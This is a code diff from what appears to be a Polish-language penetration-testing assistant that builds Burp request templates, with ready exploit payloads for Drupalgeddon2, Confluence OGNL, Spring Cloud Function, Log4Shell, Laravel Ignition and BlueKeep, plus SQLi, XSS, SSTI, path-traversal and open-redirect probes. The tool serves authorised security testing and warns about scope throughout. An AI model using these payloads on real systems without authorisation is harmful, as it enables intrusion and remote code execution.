+  lines.push("• Open redirect / SSRF: parametry url/next/return/image/webhook — podstaw własny adres (Collaborator/interactsh lub domena testowa) i sprawdź Location albo callback. Dowód: nagłówek Location na obcy host lub callback OOB z żądaniem z Repeatera.");
+  lines.push("• Cache poisoning / routing: nagłówki Host, X-Forwarded-Host, X-Forwarded-For, X-Original-URL na endpointach statycznych i API; porównaj odpowiedzi dla właściwego i obcego Host. Dowód: zatruta odpowiedź/cache lub obejście routingu zróżnicowane w Repeaterze/Comparer.");
   lines.push("• Zasada dowodu: dla każdego testu zapisz narzędzie, komendę/żądanie, czas i odpowiedź; potwierdzenie wersji (nagłówek + plik) musi poprzedzać jakikolwiek payload z PoC.");
   return lines;
 }
 /** Gotowe szkice żądań HTTP do wklejenia w Burp Repeater (Raw) dla tego celu. */
-/** Gotowe szkice payloadów/Burp dla konkretnych, groźnych podatności aplikacyjnych (tylko w RoE/labie). */
+/** Gotowe szkice payloadów/Burp dla konkretnych, groźnych podatności aplikacyjnych (tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE) lub w labie). */
 function techPayloadTemplates(f: Facts): string[] {
   const host = f.hostname || f.ip || "<host>";
   const stack = `${(f.technologies || []).map(t => `${t.name} ${t.version || ""}`).join(" ")} ${f.serverHeader || ""} ${f.poweredBy || ""} ${f.httpTitle || ""} ${(f.cves || []).join(" ")} ${(f.cveDetails || []).map(c => `${c.id} ${c.title || ""}`).join(" ")}`.toLowerCase();
   const hasCve = (id: string) => (f.cveDetails || []).some(c => c.id.toUpperCase() === id);
   const out: string[] = [];
   if (/drupal/.test(stack) || hasCve("CVE-2018-7600")) {
-    out.push(`# Drupalgeddon2 (CVE-2018-7600) — Drupal 7 < 7.58 oraz 8.3 < 8.3.9 / 8.4 < 8.4.8 / 8.5 < 8.5.1. Najpierw potwierdź wersję (CHANGELOG.txt / odpowiedź) i używaj wyłącznie kopii/labu w RoE. Marker: id/whoami, bez niszczących poleceń.\nPOST /user/register?element_parents=account/mail/%23value&ajax_form=1&_wrapper_format=drupal_ajax HTTP/1.1\nHost: ${host}\nContent-Type: application/x-www-form-urlencoded\nConnection: close\n\nform_id=user_register_form&_drupal_ajax=1&mail[#post_render][]=exec&mail[#type]=markup&mail[#markup]=id\n# Drupal 8: ten sam payload na /user/register?element_parents=account/mail/%23value&ajax_form=1&_wrapper_format=drupal_ajax`);
+    out.push(`# Drupalgeddon2 (CVE-2018-7600) — Drupal 7 < 7.58 oraz 8.3 < 8.3.9 / 8.4 < 8.4.8 / 8.5 < 8.5.1. Najpierw potwierdź wersję (CHANGELOG.txt / odpowiedź) i używaj wyłącznie kopii/labu w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE). Marker: id/whoami, bez niszczących poleceń.\nPOST /user/register?element_parents=account/mail/%23value&ajax_form=1&_wrapper_format=drupal_ajax HTTP/1.1\nHost: ${host}\nContent-Type: application/x-www-form-urlencoded\nConnection: close\n\nform_id=user_register_form&_drupal_ajax=1&mail[#post_render][]=exec&mail[#type]=markup&mail[#markup]=id\n# Drupal 8: ten sam payload na /user/register?element_parents=account/mail/%23value&ajax_form=1&_wrapper_format=drupal_ajax`);
   }
   if ((f.openPorts || []).includes(3389) || (f.portDetails || []).some(p => p.port === 3389) || hasCve("CVE-2019-0708") || /windows|rdp/.test(stack)) {
     out.push(`# BlueKeep (CVE-2019-0708) — RDP pre-auth RCE (Windows 7 / 2008 / 2008 R2). To NIE jest test HTTP: Burp służy tylko do zapisu ruchu, jeśli używasz tunelu/proxy. Najpierw nieinwazyjnie: nmap -sV -p 3389 ${host} --script rdp-ntlm-info (OS/wersja). Test exploita wyłącznie w labie/kopii — moduł MSF może wywołać BSOD/restart!\n# msfconsole: use exploit/windows/rdp/cve_2019_0708_bluekeep_rce ; set RHOSTS ${host} ; set RPORT 3389 ; check (payload dopiero po check w labie)\n# Burp: dla samego RDP Repeater nie ma zastosowania — udokumentuj wersję z nmap i wynik check.`);
   }
   if (/confluence|atlassian|jira/.test(stack) || hasCve("CVE-2022-26134") || hasCve("CVE-2023-22527")) {
-    out.push(`# Confluence OGNL (CVE-2022-26134; pokrewne CVE-2023-22527) — najpierw potwierdź produkt/wersję (/login.action, /status, nagłówki) i zakres RoE. Payload OGNL w ścieżce URL (marker id; bez niszczących komend).\nGET /%24%7B%28%23a%3D%40java.lang.Runtime%40getRuntime%28%29.exec%28%22id%22%29%29%7D/ HTTP/1.1\nHost: ${host}\nConnection: close\n# Dekodowany payload: \${(#a=@java.lang.Runtime@getRuntime().exec("id"))} — w Repeaterze wklej zakodowaną ścieżkę 1:1, obserwuj treść odpowiedzi (wynik id) i status.`);
+    out.push(`# Confluence OGNL (CVE-2022-26134; pokrewne CVE-2023-22527) — najpierw potwierdź produkt/wersję (/login.action, /status, nagłówki) i zakres uzgodnionego zakresu testu (Rules of Engagement, czyli RoE). Payload OGNL w ścieżce URL (marker id; bez niszczących komend).\nGET /%24%7B%28%23a%3D%40java.lang.Runtime%40getRuntime%28%29.exec%28%22id%22%29%29%7D/ HTTP/1.1\nHost: ${host}\nConnection: close\n# Dekodowany payload: \${(#a=@java.lang.Runtime@getRuntime().exec("id"))} — w Repeaterze wklej zakodowaną ścieżkę 1:1, obserwuj treść odpowiedzi (wynik id) i status.`);
   }
   if (/spring|spring cloud|function router|spring-cloud-function/.test(stack) || hasCve("CVE-2022-22963")) {
-    out.push(`# Spring Cloud Function SpEL (CVE-2022-22963) — dotyczy spring-cloud-function 3.1.6 / 3.2.2 (i starszych w konfiguracji routing). Najpierw potwierdź endpoint /functionRouter i wersję; test tylko w labie/RoE.\nPOST /functionRouter HTTP/1.1\nHost: ${host}\nspring.cloud.function.routing-expression: T(java.lang.Runtime).getRuntime().exec("id")\nContent-Type: application/x-www-form-urlencoded\nContent-Length: 4\nConnection: close\n\ntest\n# Dowód: wynik polecenia w odpowiedzi/body albo callback OOB (Collaborator/interactsh-client), jeśli wynik jest ukryty.`);
+    out.push(`# Spring Cloud Function SpEL (CVE-2022-22963) — dotyczy spring-cloud-function 3.1.6 / 3.2.2 (i starszych w konfiguracji routing). Najpierw potwierdź endpoint /functionRouter i wersję; test tylko w labie lub w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE).\nPOST /functionRouter HTTP/1.1\nHost: ${host}\nspring.cloud.function.routing-expression: T(java.lang.Runtime).getRuntime().exec("id")\nContent-Type: application/x-www-form-urlencoded\nContent-Length: 4\nConnection: close\n\ntest\n# Dowód: wynik polecenia w odpowiedzi/body albo callback OOB (Collaborator/interactsh-client), jeśli wynik jest ukryty.`);
   }
+  out.push(`# SQLi — uniwersalny test na parametrze (najpierw ręcznie w Repeaterze; potem sqlmap -u "<URL>" -p <param> --batch --level 1 --risk 1 --technique=B). Najpierw sprawdź parametr, który realnie trafia do zapytania (np. id, q, sort, filter).\nGET /<ścieżka>?id=1' HTTP/1.1\nHost: ${host}\nConnection: close\n# Dowód: zmiana odpowiedzi/błędu SQL przy cudzysłowie, różnica czasu dla 1' AND SLEEP(3)-- - (time-based) lub UNION z tym samym typem kolumn.`);
+  out.push(`# XSS — test odbicia/kontekstu (dopasuj parametr i miejsce odbicia w HTML/atrybucie/JS; dalfox url "<URL>" --silent)\nGET /<ścieżka>?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E HTTP/1.1\nHost: ${host}\nConnection: close\n# Markery kontekstowe: \" onmouseover=alert(1) x=\" · '><svg/onload=alert(1)> · javascript:alert(1) w atrybucie href. Dowód: odpowiedź z niezakodowanym payloadem lub wykonanie markera w przeglądarce/DOM Invaderze.`);
+  out.push(`# SSTI — rozpoznanie silnika szablonów (marker matematyczny, nie RCE; potem tplmap tylko w labie/zakresie)\nGET /<ścieżka>?name=%7B%7B7*7%7D%7D HTTP/1.1\nHost: ${host}\nConnection: close\n# Warianty: {{7*7}} (Jinja2/Twig), \${7*7} (Freemarker/JSP EL), <%= 7*7 %> (ERB), #{7*7} (Ruby), {{7*'7'}} (Jinja2/Twig rozróżnienie). Dowód: odpowiedź z '49' zamiast literalnego znacznika + wskazanie silnika.`);
+  out.push(`# Path traversal / LFI — próba odczytu pliku systemowego przez parametr pliku/ścieżki (kodowanie i podwójne kodowanie)\nGET /<ścieżka>?file=../../../../etc/passwd HTTP/1.1\nHost: ${host}\nConnection: close\n# Warianty: ....//....//etc/passwd · %2e%2e%2f%2e%2e%2fetc%2fpasswd · /etc/passwd%00 · php://filter/convert.base64-encode/resource=index.php (PHP). Dowód: treść pliku (zredagowana) lub błąd ujawniający ścieżkę — bez pobierania danych wrażliwych.`);
+  out.push(`# Open redirect — sprawdź, czy parametr powrotu/next/url akceptuje obcy host (użyj własnej domeny testowej)\nGET /<ścieżka>?next=https://evil.example/ HTTP/1.1\nHost: ${host}\nConnection: close\n# Warianty: //evil.example · https:evil.example · /\\evil.example · %2f%2fevil.example. Dowód: odpowiedź 301/302 z Location: https://evil.example/ lub meta refresh/JS redirect na obcy host.`);
+  out.push(`# Reset hasła — token jednorazowy i ważność (dwa żądania z tym samym tokenem / użycie po zmianie hasła; tylko własne konto testowe)\nPOST /<ścieżka-resetu> HTTP/1.1\nHost: ${host}\nContent-Type: application/x-www-form-urlencoded\nConnection: close\n\ntoken=<token-z-maila-testowego>&password=<nowe-haslo-testowe>\n# Dowód: drugie użycie tego samego tokenu nadal działa (200/302) lub token akceptowany po zmianie hasła/innego konta.`);
+  out.push(`# Upload pliku — sprawdź walidację rozszerzenia, Content-Type i miejsca zapisu (ogranicz do pliku testowego .txt z markerem, bez webshell!)\nPOST /<ścieżka-uploadu> HTTP/1.1\nHost: ${host}\nContent-Type: multipart/form-data; boundary=----BURP\nConnection: close\n\n------BURP\nContent-Disposition: form-data; name="file"; filename="test.txt"\nContent-Type: text/plain\n\nMARKER-UPLOAD-TEST\n------BURP--\n# Warianty: podwójne rozszerzenie (test.php.txt / test.txt.php), zmiana Content-Type na image/png, ścieżka ../. Dowód: URL pobrania pliku z poprawną treścią markera (bez wykonywania kodu).`);
+  if (/wordpress|woocommerce/.test(stack) || f.wpChecks?.length) out.push(`# WordPress — enumerate użytkowników i metody XML-RPC (odczyt; bez brute-force)\nGET /wp-json/wp/v2/users HTTP/1.1\nHost: ${host}\nConnection: close\n# Osobno: GET /?author=1 (redirect do /author/<login>/) · POST /xmlrpc.php z body: <?xml version="1.0"?><methodCall><methodName>system.listMethods</methodName><params></params></methodCall>\n# Dowód: lista użytkowników w JSON lub odpowiedź XML z listą metod (dostęp do xmlrpc.php).`);
+  if (/log4j|log4shell|java|spring/.test(stack) || hasCve("CVE-2021-44228")) out.push(`# Log4Shell (CVE-2021-44228) — JNDI lookup w nagłówkach/parametrach, które trafiają do logów. Najpierw potwierdź wersję Log4j; payload tylko z własnym Collaboratorem/interactsh (bez pobierania klas).\nGET / HTTP/1.1\nHost: ${host}\nUser-Agent: \${jndi:ldap://<twoje-id>.oast.pro/a}\nX-Forwarded-For: \${jndi:ldap://<twoje-id>.oast.pro/a}\nConnection: close\n# Dowód: callback DNS/LDAP/HTTP z Twojego adresu OOB w sesji Collaboratora/interactsh.`);
+  if (/laravel|ignition|php/.test(stack) && (/laravel|ignition/.test(stack) || (f.exposures || []).some(e => /ignition/i.test(e.path)))) out.push(`# Laravel Ignition (CVE-2021-3129) — tylko gdy debug mode i /_ignition/execute-solution są dostępne; potwierdź wersję i zakres, test wyłącznie w labie/kopii.\nPOST /_ignition/execute-solution HTTP/1.1\nHost: ${host}\nContent-Type: application/json\nConnection: close\n\n{"solution":"Facade\\Ignition\\Solutions\\MakeViewVariableOptionalSolution","parameters":{"variableName":"x","viewFile":"<ścieżka-do-pliku-lub-logu>"}}\n# Dowód: odpowiedź potwierdzająca wykonanie solution / błąd ujawniający ścieżkę; pełny łańcuch RCE (phar/log) tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE) na kopii.`);
   return out;
 }
 function burpRawTemplates(f: Facts): string {
@@ -5472,8 +5498,13 @@ function burpRawTemplates(f: Facts): string {
   if (ep || f.pageInfo?.endpoints?.length) out.push(`# 9) JSON API — test walidacji/NoSQLi/mass assignment (podmień body na realne pole z JS; dowód: zmiana obiektu/odpowiedzi)\nPOST ${ep || "/api/"} HTTP/1.1\nHost: ${host}\nContent-Type: application/json\nAuthorization: Bearer <token-testowy>\nConnection: close\n\n{"id":1,"role":"admin","__proto__":{"isAdmin":true}}`);
   if ((f.pageInfo?.endpoints || []).some(e => /graphql/i.test(e)) || /graphql/.test(`${(f.technologies || []).map(t => t.name).join(" ")}`.toLowerCase())) out.push(`# 10) GraphQL — introspekcja i autoryzacja per field (BApp InQL robi to automatycznie; dowód: schema lub dane obiektu B dla sesji A)\nPOST /graphql HTTP/1.1\nHost: ${host}\nContent-Type: application/json\nConnection: close\n\n{"query":"{__schema{types{name fields{name}}}}"}`);
   if ((f.cookieIssues || []).some(c => /jwt/i.test(c)) || /jwt|oauth|openid|keycloak|auth0/.test(`${(f.technologies || []).map(t => t.name).join(" ")} ${f.serverHeader || ""}`.toLowerCase())) out.push(`# 11) JWT — sprawdź alg=none / słaby sekret / kid (BApp JWT Editor; dowód: zaakceptowany zmodyfikowany token albo wyraźne odrzucenie)\nGET ${basePath} HTTP/1.1\nHost: ${host}\nAuthorization: Bearer <token-z-konta-A>\nConnection: close`);
-  if (f.robotsDisallow?.length) out.push(`# 12) Ścieżka z robots.txt (${f.robotsDisallow[0]}) — sprawdź, czy nie jest publicznie dostępna bez uwierzytelnienia (tylko odczyt w RoE)\nGET ${f.robotsDisallow[0].startsWith("/") ? f.robotsDisallow[0] : `/${f.robotsDisallow[0]}`} HTTP/1.1\nHost: ${host}\nConnection: close`);
+  if (f.robotsDisallow?.length) out.push(`# 12) Ścieżka z robots.txt (${f.robotsDisallow[0]}) — sprawdź, czy nie jest publicznie dostępna bez uwierzytelnienia (tylko odczyt w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE))\nGET ${f.robotsDisallow[0].startsWith("/") ? f.robotsDisallow[0] : `/${f.robotsDisallow[0]}`} HTTP/1.1\nHost: ${host}\nConnection: close`);
   if ((f.httpMethods || []).some(m => ["PUT", "DELETE", "PATCH"].includes(m)) || f.pageInfo?.forms) out.push(`# 13) Metoda zapisu / override — sprawdź, czy PUT/DELETE lub X-HTTP-Method-Override przechodzi na spokojnym zasobie (dowód: status i zmiana stanu testowego obiektu)\nPUT ${basePath} HTTP/1.1\nHost: ${host}\nX-HTTP-Method-Override: PUT\nContent-Type: application/json\nConnection: close\n\n{"test":"burp-marker"}`);
+  out.push(`# 14) IDOR/BOLA — dwa konta testowe: to samo żądanie z tokenem A na obiekt należący do B (podmień <id> na realne z JS/HTML). Dowód: 200 + dane obiektu B dla sesji A.\nGET /api/<zasób>/<id-obiektu-B> HTTP/1.1\nHost: ${host}\nAuthorization: Bearer <token-A>\nCookie: <sesja-A>\nConnection: close`);
+  if (f.pageInfo?.passwordForms || f.pageInfo?.forms) out.push(`# 15) Reset hasła — wyślij na własne konto testowe, potem powtórz ten sam token (sprawdź jednorazowość i ważność)\nPOST /<ścieżka-resetu> HTTP/1.1\nHost: ${host}\nContent-Type: application/x-www-form-urlencoded\nConnection: close\n\ntoken=<token-z-maila-testowego>&password=<nowe-haslo-testowe>`);
+  if (f.pageInfo?.forms || f.pageInfo?.endpoints?.length) out.push(`# 16) Upload — plik testowy z markerem (bez webshella), sprawdź walidację typu i ścieżkę zapisu\nPOST /<ścieżka-uploadu> HTTP/1.1\nHost: ${host}\nContent-Type: multipart/form-data; boundary=----BURP\nConnection: close\n\n------BURP\nContent-Disposition: form-data; name="file"; filename="test.txt"\nContent-Type: text/plain\n\nMARKER-UPLOAD-TEST\n------BURP--`);
+  if (f.pageInfo?.forms) out.push(`# 17) CSRF — to samo żądanie zmiany (e-mail/hasło/profil) bez tokenu CSRF lub z tokenem z innej sesji; obserwuj, czy serwer przyjmuje zmianę\nPOST /<ścieżka-zmiany> HTTP/1.1\nHost: ${host}\nContent-Type: application/x-www-form-urlencoded\nOrigin: https://evil.example\nCookie: <sesja-ofiary-testowej>\nConnection: close\n\nemail=test%40example.com&csrf_token=`);
+  out.push(`# 18) Open redirect — parametr powrotu na obcy host testowy (dowód: Location na https://evil.example/)\nGET /<ścieżka>?next=https://evil.example/ HTTP/1.1\nHost: ${host}\nConnection: close`);
   const techTemplates = techPayloadTemplates(f);
   if (techTemplates.length) out.push(...techTemplates);
   return out.join("\n\n");
@@ -5488,7 +5519,7 @@ function burpFindingPlaybook(f: Facts): string[] {
   if (f.pageInfo?.sourceMaps?.length) item(`Source maps (${f.pageInfo.sourceMaps.length})`, "Site map + Repeater (pobierz mapę przez proxy)", "pobierz pliki .map, wyszukaj endpointy/klucze (gitleaks/grep), porównaj z listą endpointów z JS", "zredagowany ślad z mapy + lista endpointów/sekwencji do testu");
   if ((f.pageInfo?.endpoints?.length || 0) > 0) item(`Endpointy/API z JS (${f.pageInfo!.endpoints!.length})`, "Repeater + BApp Autorize + Param Miner", "wyślij każdy endpoint z tokenem konta testowego A, potem B (Autorize flaguje obejście); Param Miner na ukryte parametry/nagłówki", "odpowiedź z danymi obiektu B dla sesji A albo wyraźna różnica uprawnień");
   if ((f.pageInfo?.forms || 0) > 0) item(`Formularze (${f.pageInfo!.forms}${f.pageInfo!.passwordForms ? `, ${f.pageInfo!.passwordForms} z hasłem` : ""})`, "Intercept + Repeater", "sprawdź metodę (POST dla haseł), token CSRF (usuń/podmień), walidację serwerową (zmień/usuń pole), nagłówki Origin/Referer", "żądanie i odpowiedź po manipulacji + porównanie z poprawnym żądaniem");
-  if (f.openAdminPanels?.length) item(`Publiczne panele admin (${f.openAdminPanels.length})`, "Intercept/Repeater", "przechwyć logowanie: polityka haseł, komunikaty błędów (enumeracja kont), MFA, lockout po kontrolowanej serii prób; bez brute-force poza RoE", "żądanie logowania + dowód MFA/lockoutu (lub ich braku)");
+  if (f.openAdminPanels?.length) item(`Publiczne panele admin (${f.openAdminPanels.length})`, "Intercept/Repeater", "przechwyć logowanie: polityka haseł, komunikaty błędów (enumeracja kont), MFA, lockout po kontrolowanej serii prób; bez brute-force poza uzgodnionym zakresem testu (Rules of Engagement, czyli RoE)", "żądanie logowania + dowód MFA/lockoutu (lub ich braku)");
   if ((f.httpMethods || []).some(m => ["PUT", "DELETE", "PATCH", "TRACE", "CONNECT"].includes(m))) item(`Metody HTTP (${(f.httpMethods || []).filter(m => ["PUT", "DELETE", "PATCH", "TRACE", "CONNECT"].includes(m)).join(", ")})`, "Repeater (OPTIONS, a potem metoda z listy na spokojnym zasobie)", "porównaj statusy i Allow z GET; X-HTTP-Method-Override jako wariant", "żądanie + status i treść odpowiedzi dla każdej metody");
   if (f.kevCves?.length || f.cveDetails?.length) item(`CVE${f.kevCves?.length ? ` (KEV: ${f.kevCves.length})` : ""}`, "Repeater 1:1 z payloadem z PoC + proxy dla msfconsole", "wklej payload z exploitów w Repeaterze w miejsce wskazane w PoC; ruch z modułu MSF przepuść przez Burp (HTTP history = dowód)", "żądanie i odpowiedź + czas wykonania; przy MSF wynik check i ruch z proxy");
   if (f.wpChecks?.length || (f.technologies || []).some(t => /wordpress/i.test(t.name))) item("WordPress", "WPScan + Repeater/Intruder", "sprawdź /wp-json/wp/v2/users, ?author=1, /xmlrpc.php, REST API i nonce wtyczek; wersje wtyczek porównaj z CVE", "lista użytkowników/wersji + żądania z Repeatera");
@@ -5498,7 +5529,7 @@ function burpFindingPlaybook(f: Facts): string[] {
   if (f.passwordFormCacheIssue) item("Cache'owanie stron z hasłem", "Repeater (2× żądanie) + przeglądarka", "sprawdź nagłówki Cache-Control/Age/X-Cache i czy odpowiedź z danymi logowania jest współdzielona między użytkownikami", "nagłówki cache + ta sama odpowiedź dla dwóch sesji testowych");
   if (f.httpRedirects?.length || f.httpFinalUrl) item("Przekierowania / finalny host", "Repeater (bez auto-follow i z follow)", "przejdź każdy hop, sprawdź Location i cel końcowy; testuj parametr przekierowania na obcy host", "łańcuch 301/302 z nagłówkami Location i porównanie celu");
   if (f.mixedContent?.length || f.sriIssues?.length) item(`Zasoby zewnętrzne (mixed content: ${f.mixedContent?.length || 0}, bez SRI: ${f.sriIssues?.length || 0})`, "Site map + HTTP history", "zidentyfikuj skrypty/stylesheety ładowane po HTTP lub bez integrity; oceń możliwość podmiany", "lista URL-i podatnych na podmianę + nagłówki odpowiedzi");
-  if (f.robotsDisallow?.length || f.sitemaps?.length) item(`Ścieżki z robots.txt/sitemap (${(f.robotsDisallow?.length || 0) + (f.sitemaps?.length || 0)})`, "Repeater + Site map", "sprawdź ścieżki z robots.txt i sitemap.xml pod kątem dostępu bez autoryzacji (tylko odczyt w RoE)", "żądanie + status/treść dla każdej istotnej ścieżki");
+  if (f.robotsDisallow?.length || f.sitemaps?.length) item(`Ścieżki z robots.txt/sitemap (${(f.robotsDisallow?.length || 0) + (f.sitemaps?.length || 0)})`, "Repeater + Site map", "sprawdź ścieżki z robots.txt i sitemap.xml pod kątem dostępu bez autoryzacji (tylko odczyt w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE))", "żądanie + status/treść dla każdej istotnej ścieżki");
   if (f.securityScore !== undefined && f.securityScore < 75) item(`Nagłówki bezpieczeństwa (${f.securityScore}%)`, "HTTP history (filtr odpowiedzi) + Repeater", "potwierdź brakujące nagłówki (HSTS, CSP, X-Frame-Options, X-Content-Type-Options, Referrer-Policy, Permissions-Policy) w odpowiedziach różnych ścieżek", "lista nagłówków odpowiedzi per URL + wskazanie braków");
   if (!lines.length) return ["Brak szczegółowych ustaleń do dopasowania — wykonaj baseline w Burpie: Target → Scope → Add cel, Proxy → HTTP history (Site map), Repeater dla każdego parametru z kontrolowanymi wartościami testowymi, a potem wróć do tej karty po wzbogaceniu skanu."];
   lines.push("• Zawsze: zapisuj żądanie/odpowiedź (Burp → Save items / kopiuj jako curl), oznaczaj kolorami (czerwony = potwierdzone, żółty = hipoteza) i dodawaj czas wykonania — to format dowodu w raporcie.");
@@ -6827,7 +6858,7 @@ async function addExposureIntel(hostname: string, facts: Facts, out: Card[]): Pr
     v: [
       `1. Potwierdź w Burp Repeaterze lub poleceniem: curl -skI ${origin}<ścieżka> — obejrzyj status, nagłówki i typ treści.`,
       "2. Nie pobieraj hurtowo baz, backupów ani danych osobowych — wystarczy pierwszy nagłówek i krótki zredagowany fragment jako dowód.",
-      "3. Publiczne proxy może zwrócić odpowiedź z cache lub inny wariant treści — potwierdź bezpośrednio na celu w zakresie RoE.",
+      "3. Publiczne proxy może zwrócić odpowiedź z cache lub inny wariant treści — potwierdź bezpośrednio na celu w zakresie uzgodnionego zakresu testu (Rules of Engagement, czyli RoE).",
       "4. Prawdziwe sekrety: natychmiast rotuj klucze, usuń plik z serwera oraz z historii repozytorium i sprawdź logi użycia.",
       `5. Testuj też warianty ścieżek (np. /.git/config, /.env.bak, /actuator/heapdump, /swagger-ui.html) tylko po potwierdzeniu, że należą do celu i są w zakresie.`,
     ].join("\n"),
@@ -7062,8 +7093,8 @@ async function addPageDeepIntel(facts: Facts, out: Card[], originUsed: string, r
     k: "Pentester — co z tym zrobić w Burp / Kali",
     v: [
       "1. Site map: dodaj wszystkie endpointy z JS i podstron do Scope; przejrzyj odpowiedzi (200/401/403) i porównaj z ruchem przeglądarki.",
-      "2. Autoryzacja: Repeater + BApp Autorize — sesja A na zasoby B (IDOR/BOLA); sprawdź też brak tokenu (test wymuszenia uwierzytelnienia) i metody zapisu tylko w RoE.",
-      "3. Parametry: dla każdego parametru z JS/formularza sprawdź walidację i typ; do XSS użyj dalfox, do wstrzyknięć poleceń commix (tylko na kopii/URL z parametrem z Burpa, w RoE).",
+      "2. Autoryzacja: Repeater + BApp Autorize — sesja A na zasoby B (IDOR/BOLA); sprawdź też brak tokenu (test wymuszenia uwierzytelnienia) i metody zapisu tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE).",
+      "3. Parametry: dla każdego parametru z JS/formularza sprawdź walidację i typ; do XSS użyj dalfox, do wstrzyknięć poleceń commix (tylko na kopii/URL z parametrem z Burpa, w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE)).",
       "4. Sekrety/source maps: pobierz .map z HTTP history, przeszukaj gitleaks/trufflehog; prawdziwe klucze rotuj natychmiast.",
       "5. Podstrony: sprawdź formularze (CSRF, GET z hasłem, action na HTTP/obcy host) i nowe endpointy; nie fuzzuj agresywnie — katana/ffuf tylko z niskim limitem żądań i wyłącznie w zakresie.",
     ].join("\n"),
@@ -7804,7 +7835,7 @@ async function addHttpHeadersIntel(hostname: string | undefined, ip: string, fac
       const risky = facts.httpMethods.filter(m => ["PUT", "DELETE", "PATCH", "TRACE", "CONNECT"].includes(m));
       if (risky.length) {
         prio.push(`🟠 Ryzykowne metody HTTP (${risky.join(", ")}): wyłącz nieużywane metody i wymuś kontrolę dostępu.`);
-        repeater.push(`Metody HTTP (${risky.join(", ")}): Repeater — OPTIONS na spokojnym zasobie, potem TRACE/PUT/DELETE tylko w RoE; porównaj Allow i statusy z GET.`);
+        repeater.push(`Metody HTTP (${risky.join(", ")}): Repeater — OPTIONS na spokojnym zasobie, potem TRACE/PUT/DELETE tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE); porównaj Allow i statusy z GET.`);
       }
     }
     if (facts.uncommonHeaders?.length) prio.push(`🔵 Nietypowe nagłówki (${facts.uncommonHeaders.length}): ${facts.uncommonHeaders.slice(0, 8).join(", ")} — sprawdź, czy nie ujawniają stosu, hostów wewnętrznych lub mechanizmów debug.`);
@@ -8967,10 +8998,10 @@ function cveAge(published?: string): string {
 /** Praktyczna podpowiedź „jak testować / czym potwierdzić” dopasowana do klasy podatności CVE (CWE + słowa kluczowe). */
 function cveTestHint(c: CveMeta): string {
   const t = `${c.cwe || ""} ${c.title || ""} ${(c.description || "").slice(0, 600)}`.toLowerCase();
-  if (/cwe-89|sql injection|sqli/.test(t)) return "SQLi — wstrzyknij payload z PoC w parametr w Burp Repeaterze, porównaj treści/czasy odpowiedzi (boolean/time-based); sqlmap tylko w RoE; dowód: różnica odpowiedzi lub błąd SQL.";
+  if (/cwe-89|sql injection|sqli/.test(t)) return "SQLi — wstrzyknij payload z PoC w parametr w Burp Repeaterze, porównaj treści/czasy odpowiedzi (boolean/time-based); sqlmap tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE); dowód: różnica odpowiedzi lub błąd SQL.";
   if (/cwe-79|cross-site scripting|\bxss\b/.test(t)) return "XSS — Repeater: payload z PoC w parametr/nagłówek, sprawdź odbicie i kontekst w odpowiedzi; przy stored XSS druga przeglądarka/konto testowe; dowód: wykonany marker (alert/console).";
   if (/cwe-78|command injection|os command|remote code execution|\brce\b|code injection|code execution|deserial|insecure deserialization|cwe-502|cwe-94|cwe-77|jndi|log4shell/.test(t)) return "RCE/wykonanie kodu — najpierw check/nieinwazyjny test w labie; na celu jeden payload 1:1 w Burp Repeaterze (lub msf check), obserwuj odpowiedź i czasy; przy blind użyj Collaboratora; dowód: wynik polecenia/callback.";
-  if (/cwe-918|server-side request forgery|\bssrf\b/.test(t)) return "SSRF — w parametrze URL/host/plik podstaw adres Burp Collaboratora; sprawdź, czy serwer wykonuje żądanie (DNS/HTTP callback) i czy da się sięgnąć do metadanych/usług wewnętrznych (tylko w RoE); dowód: callback Collaboratora.";
+  if (/cwe-918|server-side request forgery|\bssrf\b/.test(t)) return "SSRF — w parametrze URL/host/plik podstaw adres Burp Collaboratora; sprawdź, czy serwer wykonuje żądanie (DNS/HTTP callback) i czy da się sięgnąć do metadanych/usług wewnętrznych (tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE)); dowód: callback Collaboratora.";
   if (/cwe-611|\bxxe\b|xml external/.test(t)) return "XXE — Repeater: podmień XML na payload z PoC z zewnętrznym DTD/encją; przy blind DTD na Collaboratorze; dowód: ujawniona treść pliku lub callback.";
   if (/cwe-22|cwe-23|path traversal|directory traversal|\blfi\b|local file inclusion|\brfi\b|file inclusion|arbitrary file read/.test(t)) return "Path traversal/LFI — Repeater: podmień parametr ścieżki na payload z PoC (../../, wrapper php://filter), porównaj treść odpowiedzi; dowód: odczytany plik/ścieżka.";
   if (/cwe-434|unrestricted upload|arbitrary file upload|file upload/.test(t)) return "Upload pliku — Repeater/Intruder: wyślij plik testowy z rozszerzeniem/typem z PoC, sprawdź, czy trafia do webroot i czy jest wykonywany; dowód: dostępny URL pliku lub wykonany marker.";
@@ -8980,7 +9011,7 @@ function cveTestHint(c: CveMeta): string {
   if (/cwe-601|open redirect|url redirection/.test(t)) return "Open redirect — Repeater: podstaw parametr url/next/return z PoC na obcy host i sprawdź nagłówek Location; dowód: 3xx na zewnętrzną domenę.";
   if (/cwe-400|denial of service|\bdos\b|resource exhaustion/.test(t)) return "DoS — NIE testuj na produkcji; weryfikuj wyłącznie w labie/na kopii i tylko w uzgodnionym zakresie; dowód: opis mechanizmu + potwierdzenie wersji.";
   if (/cwe-200|cwe-209|information disclosure|info disclosure|exposure of sensitive|sensitive information/.test(t)) return "Info disclosure — pasywnie: sprawdź odpowiedź/plik z PoC w HTTP history, bez wysyłania destrukcyjnych payloadów; dowód: zrzut ujawnionej treści (zredagowany).";
-  if (/default credential|default password|hardcoded|weak password/.test(t)) return "Domyślne/stałe dane — sprawdź tylko na kontach testowych w RoE, bez brute-force; dowód: udane logowanie testowe (bez kopiowania danych).";
+  if (/default credential|default password|hardcoded|weak password/.test(t)) return "Domyślne/stałe dane — sprawdź tylko na kontach testowych w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE), bez brute-force; dowód: udane logowanie testowe (bez kopiowania danych).";
